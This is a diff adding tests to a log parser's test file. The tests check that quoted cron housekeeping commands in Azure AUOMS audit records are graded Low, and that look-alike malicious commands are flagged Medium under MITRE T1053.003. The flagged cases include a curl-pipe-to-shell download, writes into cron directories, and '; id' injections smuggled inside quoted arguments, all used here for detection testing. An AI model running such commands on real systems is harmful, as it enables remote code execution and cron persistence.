@@ -408,6 +408,73 @@ describe("parseAuditdLog — hex values, the machine in the key and calm grades 
     }
   });
 
+  // #4197: the Azure Linux collector (AUOMS) keeps shell quotes around an argument that needs them.
+  const auoms = (exe: string, cmdline: string): string =>
+    `type=AUOMS_EXECVE audit(1764928800.123:${n++}): SchemaVersion="1" node=db01 syscall=execve success=yes exit=0 pid=10 user=root uid=0 comm="x" exe="${exe}" cmdline="${cmdline}" redactors= containerid=`;
+  const quotedLogger = (pid: string): string =>
+    `logger -p cron.notice -t run-parts[${pid}] "(/etc/cron.hourly) starting 0anacron"`;
+
+  it.each([
+    ["/usr/bin/dash", '/bin/sh -c "cd / && run-parts --report /etc/cron.hourly"'],
+    ["/usr/bin/dash", '/bin/sh -c "   cd / && run-parts --report /etc/cron.hourly"'],
+    [
+      "/usr/bin/dash",
+      '/bin/sh -c "test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )"',
+    ],
+    [
+      "/usr/bin/dash",
+      '/bin/sh -c "test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }"',
+    ],
+    ["/usr/bin/bash", '/bin/bash -c "run-parts /etc/cron.hourly"'],
+    ["/usr/bin/bash", '/bin/sh -c "nice run-parts /etc/cron.daily"'],
+    ["/usr/bin/logger", quotedLogger("4410")],
+    ["/usr/bin/logger", 'logger -p cron.notice -t "run-parts(/etc/cron.daily)[4410]" "starting man-db.cron"'],
+    ["/usr/bin/sed", String.raw`sed $'1i\\n/etc/cron.hourly/0anacron:\\n'`],
+    [
+      "/usr/bin/gawk",
+      String.raw`awk -v progname=/etc/cron.hourly/0anacron $'progname {\n\t\t\t\t   print progname ":\n"\n\t\t\t\t   progname="";\n\t\t\t       }\n\t\t\t       { print; }'`,
+    ],
+  ])("grades housekeeping recorded with its shell quotes Low: %s %s", (exe, cmdline) => {
+    const e = one(auoms(exe, cmdline));
+    expect(e.severity).toBe("Low");
+    expect(e.mitreTechniques).not.toContain("T1053.003");
+    expect(e.description).toContain(cmdline); // the row shows the recorded quotes
+  });
+
+  it.each([
+    ["/usr/bin/dash", '/bin/sh -c "run-parts --report /etc/cron.daily; curl http://example.com/x | sh"'],
+    ["/usr/bin/dash", '/bin/sh -c "run-parts /etc/cron.hourly" "; id"'],
+    ["/usr/bin/dash", String.raw`sh -c $'run-parts /etc/cron.hourly\ncp x /etc/cron.hourly/job'`],
+    ["/usr/bin/dash", 'sh -c "echo x > /etc/cron.daily/job"'],
+    ["/usr/bin/dash", '/bin/sh -c "/tmp/run-parts /etc/cron.hourly"'],
+    ["/usr/bin/dash", String.raw`/bin/sh -c "run-parts /etc/cron.hourly\" k=v; id"`],
+    [
+      "/usr/bin/logger",
+      'logger -p cron.notice -t run-parts[4410] "(/etc/cron.hourly) starting 0anacron; cp x /etc/cron.hourly/job"',
+    ],
+    ["/usr/bin/sed", String.raw`sed -i $'1i\\n/etc/cron.hourly/0anacron:\\n' /etc/cron.hourly/job`],
+    ["/usr/bin/gawk", String.raw`awk -v progname=/etc/cron.hourly/0anacron "BEGIN { system(\"id\") }"`],
+  ])("still raises a quoted command that is not housekeeping: %s %s", (exe, cmdline) => {
+    const e = one(auoms(exe, cmdline));
+    expect(e.severity).toBe("Medium");
+    expect(e.mitreTechniques).toContain("T1053.003");
+  });
+
+  it("still raises a command whose stored text ends inside a quoted argument", () => {
+    const cmdline = String.raw`sed $'1i\' /etc/cron.hourly/0anacron:\" k=v\n1e id'`;
+    const e = one(auoms("/usr/bin/sed", cmdline));
+    expect(e.description).not.toContain("1e id"); // the reader cut it, so the rest is not on the row
+    expect(e.severity).toBe("Medium");
+    expect(e.mitreTechniques).toContain("T1053.003");
+  });
+
+  it("counts quoted log lines of two housekeeping runs in one row", () => {
+    const runs = ["4410", "5521"].map((pid) => auoms("/usr/bin/logger", quotedLogger(pid)));
+    const { events } = parseAuditdLog(runs.join("\n"));
+    expect(events).toHaveLength(1);
+    expect(events[0]).toMatchObject({ severity: "Low", count: 2 });
+  });
+
   const avc = (status: string, operation: string): string =>
     `type=AVC msg=audit(1764928800.123:${n++}): apparmor="${status}" operation="${operation}" profile="unconfined" name="docker-default" pid=77 comm="apparmor_parser"`;
 
